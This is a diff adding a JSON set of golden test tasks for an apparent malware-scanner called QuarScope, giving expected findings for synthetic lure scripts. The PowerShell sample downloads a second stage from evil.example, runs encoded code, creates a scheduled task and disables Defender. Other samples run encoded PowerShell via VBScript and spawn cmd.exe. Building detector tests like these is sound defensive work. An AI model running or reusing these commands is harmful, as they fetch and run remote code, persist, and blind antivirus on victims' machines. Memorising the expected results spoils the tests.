@@ -1,0 +1,40 @@
+{
+  "schema": "quarscope.harbor-tasks/1",
+  "name": "QuarScope RE golden tasks",
+  "tasks": [
+    {
+      "id": "pe-demo",
+      "name": "Synthetic PE demo fixture",
+      "input": { "name": "suspicious-demo.exe", "generator": "make-re-demo" },
+      "expected": { "format": "PE", "findings": ["PE-RWX"], "minScore": 50 },
+      "checks": ["stix"]
+    },
+    {
+      "id": "powershell-download-persist",
+      "name": "PowerShell encoded download and persistence",
+      "input": {
+        "name": "lure.ps1",
+        "content": "$b = [Convert]::FromBase64String(\"SQBFAFgA\")\nIEX $b\nInvoke-WebRequest http://evil.example/stage2.ps1 -OutFile a.ps1\nschtasks /create /tn Updater /tr a.ps1\nSet-MpPreference -DisableRealtimeMonitoring $true\n"
+      },
+      "expected": { "format": "PowerShell", "findings": ["SCRIPT-ENCODED", "SCRIPT-DOWNLOAD", "SCRIPT-PERSIST", "SCRIPT-DEFENDER"], "minScore": 30 }
+    },
+    {
+      "id": "vbscript-shell-run",
+      "name": "VBScript WScript.Shell execution and persistence",
+      "input": {
+        "name": "lure.vbs",
+        "content": "Set s = CreateObject(\"WScript.Shell\")\ns.Run \"powershell -enc SQBFAFgA\"\ns.Run \"schtasks /create /tn X\"\n"
+      },
+      "expected": { "format": "VBScript", "findings": ["SCRIPT-EXEC", "SCRIPT-PERSIST"], "minScore": 20 }
+    },
+    {
+      "id": "python-subprocess",
+      "name": "Python subprocess execution",
+      "input": {
+        "name": "lure.py",
+        "content": "import subprocess\nsubprocess.run([\"cmd.exe\"])\n"
+      },
+      "expected": { "format": "Python", "findings": ["SCRIPT-EXEC"], "minScore": 10 }
+    }
+  ]
+}
